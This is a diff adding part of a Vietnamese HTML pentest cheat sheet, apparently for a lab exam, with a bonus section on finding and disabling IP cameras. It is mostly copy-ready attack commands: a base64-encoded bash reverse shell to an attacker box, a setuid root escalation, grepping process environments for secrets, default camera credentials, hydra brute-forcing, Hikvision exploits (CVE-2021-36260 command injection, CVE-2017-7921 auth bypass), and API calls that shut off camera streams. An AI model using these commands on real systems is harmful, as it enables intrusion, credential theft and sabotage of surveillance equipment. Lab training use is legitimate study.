+<pre><code><span class="c-c"># Header injection — bypass IP restriction</span>
+curl -H "X-Forwarded-For: 127.0.0.1" http://IP/admin
+curl -H "X-Real-IP: 127.0.0.1" http://IP/admin
+
+<span class="c-c"># Parameter tampering — bypass authorization</span>
+?admin=true | ?role=admin | ?isAdmin=1 | ?debug=1
+
+<span class="c-c"># Encode payload bypass filter</span>
+echo "bash -i >& /dev/tcp/KALI/4444 0>&1" | base64 -w0
+<span class="c-c"># Chạy: echo BASE64 | base64 -d | bash</span>
+
+<span class="c-c"># Check source code cho creds/hints</span>
+curl -s http://IP/ | grep -i "&lt;!--\|pass\|token\|secret"
+
+<span class="c-c"># FUZZ parameter name</span>
+ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt \
+  -u "http://IP/page?FUZZ=test" -fs BASELINE_SIZE</code><button class="cp" onclick="cp(this)">copy</button></pre>
+<div class="stt" style="margin-top:12px">🐧 Linux Enum Tricks</div>
+<pre><code><span class="c-c"># Capability (thường bị bỏ sót!)</span>
+getcap -r / 2>/dev/null
+<span class="c-c"># python3 cap_setuid → python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'</span>
+
+<span class="c-c"># Env vars của processes đang chạy (hay chứa API key, DB pass)</span>
+cat /proc/*/environ 2>/dev/null | tr '\0' '\n' | grep -i "pass\|key\|token"
+
+<span class="c-c"># Lịch sử PowerShell (Windows) — dev hay gõ nhầm creds</span>
+type C:\Users\USER\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+
+<span class="c-c"># AppLocker bypass path (nếu bị chặn run exe)</span>
+<span class="c-c"># Thử chạy từ: C:\Windows\Tasks, C:\Windows\Temp, C:\Windows\System32\spool\drivers\color\</span>
+
+<span class="c-c"># Patch level (tìm kernel/software exploit)</span>
+wmic qfe list brief | sort   <span class="c-c"># Windows KB đã cài</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+</div></div></div>
+
+<!-- S30: OT / CAMERA -->
+<div class="sec" id="s30">
+<div class="sh" onclick="tog(this)"><span class="si2">🎥</span><h2>OT/ICS — Tắt Camera (Bonus Lab)</h2><span class="bdg" style="background:#7c3aed;color:#fff">OT</span><span class="ti">▼</span></div>
+<div class="sb">
+<div class="al" style="background:#1a1a2e;border-color:#7c3aed;color:#c4b5fd;margin-bottom:10px">
+<strong>Flow bonus lab:</strong> Ghép flag từ các máy → password giải nén → nhận file hướng dẫn + IP subnet mới → scan tìm camera → khai thác → tắt 3 camera
+</div>
+<div class="sub"><div class="stt">Bước 1 — Ghép flag lấy password giải nén</div>
+<pre><code><span class="c-c"># Flags từ các máy lab thường có format: FLAG{abc123}</span>
+<span class="c-c"># Ghép theo thứ tự máy (đọc instructions để biết cách ghép)</span>
+<span class="c-c"># Thường là: lấy phần trong {} nối lại hoặc ghép cả flag</span>
+
+unzip -P "PASSWORD_GHEP" bonus.zip     <span class="c-c"># hoặc</span>
+7z x bonus.7z -pPASSWORD_GHEP
+openssl enc -d -aes-256-cbc -in bonus.enc -out bonus.tar -k PASSWORD_GHEP
+tar xf bonus.tar</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Bước 2 — Scan tìm camera trong subnet mới</div>
+<pre><code><span class="c-c"># Scan port đặc trưng của camera:</span>
+nmap -sV -p 80,443,554,8080,8554,8000,37777,34567 <span class="c-o">SUBNET</span>/24 --open -oN cameras.txt
+<span class="c-c"># 554   = RTSP (video stream)</span>
+<span class="c-c"># 8000  = Hikvision SDK port</span>
+<span class="c-c"># 37777 = Dahua camera main port</span>
+<span class="c-c"># 34567 = Dahua alternative</span>
+
+nmap --script rtsp-url-brute -p 554 <span class="c-o">IP</span>
+nmap --script http-auth-finder -p 80,8080 <span class="c-o">IP</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Nhận dạng hãng camera</div>
+<div class="tw"><table>
+<tr><th>Port / Path</th><th>Hãng</th><th>Web UI</th></tr>
+<tr><td><code>:8000</code> + SDK</td><td><b>Hikvision</b></td><td><code>/doc/page/login.asp</code></td></tr>
+<tr><td><code>:37777</code></td><td><b>Dahua</b></td><td><code>/RPC2</code> hoặc UDP:37778</td></tr>
+<tr><td><code>/axis-cgi/</code></td><td>Axis</td><td><code>/axis-cgi/admin/</code></td></tr>
+<tr><td><code>/onvif/device_service</code></td><td>Generic ONVIF</td><td>Port 80/8080</td></tr>
+<tr><td><code>:554/stream</code></td><td>Generic RTSP</td><td>—</td></tr>
+</table></div>
+</div>
+<div class="sub"><div class="stt">Bước 3 — Default credentials (thử trước tiên)</div>
+<pre><code><span class="c-c"># Hikvision default:</span>
+admin:12345    admin:admin    admin:Admin12345
+<span class="c-c"># Dahua default:</span>
+admin:admin    admin:  (blank password)    888888:888888
+<span class="c-c"># Axis default:</span>
+root:pass    root:root    admin:admin
+<span class="c-c"># Generic:</span>
+admin:password    admin:1234    root:root
+
+<span class="c-c"># Brute với hydra (nếu cần):</span>
+hydra -l admin -P /usr/share/wordlists/rockyou.txt http-get://<span class="c-o">IP</span>/
+hydra -l admin -P creds.txt <span class="c-o">IP</span> http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Bước 4 — CVE exploit nếu cần (Hikvision hay gặp nhất)</div>
+<pre><code><span class="c-c"># Hikvision Unauthenticated RCE — CVE-2021-36260</span>
+curl -s "http://<span class="c-o">IP</span>/SDK/webLanguage" \
+  --data '&lt;?xml version="1.0"?>&lt;language>$(cmd)&lt;/language>'
+<span class="c-c"># PoC: curl "http://IP/SDK/webLanguage" -d '&lt;language>$(id > /tmp/pwn)&lt;/language>'</span>
+
+<span class="c-c"># Hikvision Auth Bypass — CVE-2017-7921</span>
+curl "http://<span class="c-o">IP</span>/system/deviceInfo?auth=YWRtaW46MTIZNDU="
+<span class="c-c"># base64("admin:12345") = YWRtaW46MTIZNDU=</span>
+
+<span class="c-c"># Searchsploit nếu không biết CVE:</span>
+searchsploit hikvision
+searchsploit dahua camera</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Bước 5 — Tắt camera sau khi vào được</div>
+<pre><code><span class="c-c"># Cách 1: Hikvision API (cần auth)</span>
+<span class="c-c"># Reboot camera:</span>
+curl -u admin:12345 "http://<span class="c-o">IP</span>/ISAPI/System/reboot" -X PUT
+<span class="c-c"># Disable stream:</span>
+curl -u admin:12345 "http://<span class="c-o">IP</span>/ISAPI/Streaming/channels/101" \
+  -X PUT -d '&lt;StreamingChannel>&lt;enabled>false&lt;/enabled>&lt;/StreamingChannel>'
+
+<span class="c-c"># Cách 2: Dahua API</span>
+curl -u admin: "http://<span class="c-o">IP</span>/cgi-bin/global.login" -d 'userName=admin&password='
+curl "http://<span class="c-o">IP</span>/cgi-bin/configManager.cgi?action=setConfig&Encode[0].Enable=false"
+
+<span class="c-c"># Cách 3: Python ONVIF (generic protocol)</span>
+pip install onvif-zeep
+python3 -c "
+from onvif import ONVIFCamera
+cam = ONVIFCamera('<span class="c-o">IP</span>', 80, 'admin', 'password')
+media = cam.create_media_service()
+print(media.GetProfiles())
+"
+
+<span class="c-c"># Cách 4: Nếu có shell trên camera (Linux-based)</span>
+<span class="c-c"># Kill streaming process:</span>
+ps aux | grep -i stream
+kill -9 PID_STREAM
+<span class="c-c"># Hoặc tắt dịch vụ:</span>
+/etc/init.d/rtspd stop
+systemctl stop camera-service
+
+<span class="c-c"># Verify tắt thành công:</span>
+ffprobe rtsp://<span class="c-o">IP</span>:554/stream    <span class="c-c"># → "Connection refused" = thành công</span>
+curl -s http://<span class="c-o">IP</span>:8080/        <span class="c-c"># → timeout hoặc error = tắt rồi</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">RTSP Stream — xem + tương tác</div>
+<pre><code><span class="c-c"># Xem stream (verify camera đang hoạt động):</span>
+ffplay rtsp://<span class="c-o">IP</span>:554/stream
+ffplay rtsp://admin:password@<span class="c-o">IP</span>:554/h264/ch1/main/av_stream   <span class="c-c"># Hikvision</span>
+ffplay rtsp://admin:@<span class="c-o">IP</span>:554/cam/realmonitor?channel=1          <span class="c-c"># Dahua</span>
+
+<span class="c-c"># Capture screenshot từ stream:</span>
+ffmpeg -rtsp_transport tcp -i "rtsp://admin:pass@<span class="c-o">IP</span>:554/stream" \
+  -frames:v 1 screenshot.jpg
+
+<span class="c-c"># RTSP path bruteforce:</span>
+nmap --script rtsp-url-brute -p 554 <span class="c-o">IP</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+</div></div>
+
+
+<!-- S24: LOI PHO BIEN -->
+<div class="sec" id="s24">
+<div class="sh" onclick="tog(this)"><span class="si2">⚠️</span><h2>Lỗi Phổ Biến</h2><span class="ti">▼</span></div>
+<div class="sb">
+<ul style="font-size:13px;padding-left:18px;line-height:2.4;column-count:2;column-gap:32px">
+<li>SYN scan qua proxychains → dùng <strong>-sT</strong></li>
+<li>Ping qua proxychains → thêm <strong>-Pn</strong></li>
+<li>Khác version Chisel 2 bên → tunnel fail</li>
+<li>Quên mở firewall trước Chisel server</li>
+<li>Có SeImpersonatePrivilege → <strong>GodPotato ngay!</strong></li>
+<li>Brute force quá nhiều → <strong>account lockout!</strong></li>
+<li>Quên screenshot ngay sau khi lấy flag</li>
+<li>Thấy card mạng thứ 2 → pivot NGAY!</li>
+<li>Bỏ qua port lạ (8080, 9000, 8888...) → check hết!</li>
+<li>Chuyển máy khi chưa dump xong creds → mất cơ hội spray!</li>
+</ul>
+</div></div>
+
+</main>
+<button id="bt" onclick="window.scrollTo({top:0,behavior:'smooth'})">↑</button>
+
+<script>
+function tog(h){h.parentElement.classList.toggle('col')}
+function expandAll(){document.querySelectorAll('.sec').forEach(s=>s.classList.remove('col'))}
+function collapseAll(){document.querySelectorAll('.sec').forEach(s=>s.classList.add('col'))}
+function toggleTheme(){document.body.classList.toggle('light');document.getElementById('thb').textContent=document.body.classList.contains('light')?'☀️':'🌙';localStorage.setItem('t',document.body.classList.contains('light')?'l':'d')}
+if(localStorage.getItem('t')==='l'){document.body.classList.add('light');document.getElementById('thb').textContent='☀️'}
+function go(id){const el=document.getElementById(id);if(el){el.classList.remove('col');window.scrollTo({top:el.getBoundingClientRect().top+window.scrollY-66,behavior:'smooth'})}}
+function cp(btn){const text=btn.parentElement.querySelector('code').innerText;navigator.clipboard.writeText(text).then(()=>{btn.textContent='✓';btn.classList.add('ok');setTimeout(()=>{btn.textContent='copy';btn.classList.remove('ok')},1500)})}
+function toggleNav(){document.getElementById('nav').classList.toggle('open')}
+
+const si=document.getElementById('si'),sc=document.getElementById('sc'),nr=document.getElementById('nr'),qt=document.getElementById('qt');
+let st;
+si.addEventListener('input',()=>{clearTimeout(st);st=setTimeout(doSearch,180)});
+function doSearch(){
+  const q=si.value.trim();
+  document.querySelectorAll('.hl').forEach(el=>{el.replaceWith(el.textContent);el.parentNode&&el.parentNode.normalize()});
+  if(!q){sc.textContent='';nr.style.display='none';document.querySelectorAll('.sec').forEach(s=>s.style.display='');return}
+  qt.textContent=q;let tot=0,vis=0;
+  document.querySelectorAll('.sec').forEach(sec=>{
+    if(sec.textContent.toLowerCase().includes(q.toLowerCase())){
+      sec.style.display='';sec.classList.remove('col');
+      hlNode(sec,q);const m=sec.querySelectorAll('.hl').length;tot+=m;vis++;
+    }else sec.style.display='none'
+  });
+  sc.textContent=vis>0?`${tot} kết quả`:'';nr.style.display=vis===0?'block':'none'
+}
+function hlNode(el,q){
+  const w=document.createTreeWalker(el,NodeFilter.SHOW_TEXT,null);
+  const ns=[];while(w.nextNode())ns.push(w.currentNode);
+  ns.forEach(n=>{
+    if(!n.parentElement||n.parentElement.tagName==='SCRIPT')return;
+    const idx=n.textContent.toLowerCase().indexOf(q.toLowerCase());if(idx===-1)return;
+    const sp=document.createElement('span'),b=document.createTextNode(n.textContent.slice(0,idx)),hl=document.createElement('mark'),a=document.createTextNode(n.textContent.slice(idx+q.length));
+    hl.className='hl';hl.textContent=n.textContent.slice(idx,idx+q.length);
+    sp.appendChild(b);sp.appendChild(hl);sp.appendChild(a);n.parentNode.replaceChild(sp,n)
+  })
+}
+document.addEventListener('keydown',e=>{
+  if((e.ctrlKey||e.metaKey)&&e.key==='k'){e.preventDefault();si.focus();si.select()}
+  if(e.key==='Escape'){si.value='';doSearch();si.blur()}
+});
+window.addEventListener('scroll',()=>{
+  document.getElementById('bt').classList.toggle('show',window.scrollY>300);
+  const sy=window.scrollY+80;let cur='';
+  document.querySelectorAll('.sec').forEach(s=>{if(s.offsetTop<=sy)cur=s.id});
+  document.querySelectorAll('.tl').forEach(l=>{
+    const href=l.getAttribute('onclick').match(/'([^']+)'/)?.[1];
+    l.classList.toggle('active',href===cur)
+  })
+},{passive:true});
+document.addEventListener('click',e=>{
+  const nav=document.getElementById('nav'),mb=document.getElementById('mb');
+  if(window.innerWidth<=768&&!nav.contains(e.target)&&e.target!==mb)nav.classList.remove('open')
+});
+</script>
+</body>
+</html>
